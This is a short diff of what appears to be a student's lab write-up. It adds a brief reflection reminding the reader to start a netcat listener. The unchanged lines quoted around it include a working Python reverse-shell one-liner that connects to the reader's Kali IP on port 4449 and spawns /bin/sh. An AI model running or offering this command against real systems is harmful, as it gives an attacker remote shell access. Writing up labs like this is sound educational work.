@@ -87,3 +87,7 @@ After logging in, run this command but replace XX with your kali IP and if you u
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.XX",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 ```
 <img width="1133" height="77" alt="image" src="https://github.com/user-attachments/assets/b085a578-4d71-4792-991e-25e5c444cfc1" />
+
+
+### Reflection
+This lab was super helpful but very tedious. You have to make sure you run the netcat listener or else you won't be able to login!
